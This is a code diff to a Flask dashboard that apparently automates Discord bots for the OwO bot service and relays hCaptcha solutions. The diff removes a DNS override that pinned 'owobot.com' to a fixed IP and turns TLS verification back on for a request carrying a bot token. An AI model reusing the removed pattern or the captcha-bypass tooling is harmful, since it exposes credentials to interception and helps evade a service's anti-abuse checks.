@@ -33,17 +33,6 @@ import asyncio
 from datetime import datetime, timedelta
 
 
-import socket
-
-_original_getaddrinfo = socket.getaddrinfo
-
-def patched_getaddrinfo(host, port, family=0, type=0, proto=0, flags=0):
-    if host == 'owobot.com':
-        return [(socket.AF_INET, socket.SOCK_STREAM, 6, '', ('104.21.35.189', port))]
-    return _original_getaddrinfo(host, port, family, type, proto, flags)
-
-socket.getaddrinfo = patched_getaddrinfo
-
 app = Flask(__name__)
 app.config['JSON_SORT_KEYS'] = False
 try:
@@ -751,7 +740,6 @@ def get_captcha_challenge():
 @login_required
 def submit_captcha_solution():
     """Submit hCaptcha solution from dashboard."""
-    import socket
     import requests
     
     data = request.get_json()
@@ -765,16 +753,6 @@ def submit_captcha_solution():
     if not bot:
         return jsonify({'success': False, 'error': 'Bot not found'})
     
-    _original_getaddrinfo = socket.getaddrinfo
-    
-    def patched_getaddrinfo(host, port, family=0, type=0, proto=0, flags=0):
-        if host == 'owobot.com':
-
-            return [(socket.AF_INET, socket.SOCK_STREAM, 6, '', ('104.21.35.189', port))]
-        return _original_getaddrinfo(host, port, family, type, proto, flags)
-    
-    socket.getaddrinfo = patched_getaddrinfo
-    
     headers = {
         "Authorization": bot.token,
         "Content-Type": "application/json",
@@ -784,9 +762,7 @@ def submit_captcha_solution():
     
     try:
         verify_url = "https://owobot.com/api/captcha/verify"
-        response = requests.post(verify_url, json=payload, headers=headers, verify=False, timeout=10)
-        
-        socket.getaddrinfo = _original_getaddrinfo
+        response = requests.post(verify_url, json=payload, headers=headers, verify=True, timeout=10)
         
         if response.status_code == 200:
             from modules.web_solver import WebSolver
@@ -798,7 +774,6 @@ def submit_captcha_solution():
             state.log_command("SEC", f"Captcha verification failed: {response.text}", "error")
             return jsonify({'success': False, 'error': 'Invalid captcha token'})
     except Exception as e:
-        socket.getaddrinfo = _original_getaddrinfo
         state.log_command("SEC", f"Verification error: {e}", "error")
         return jsonify({'success': False, 'error': str(e)})
     
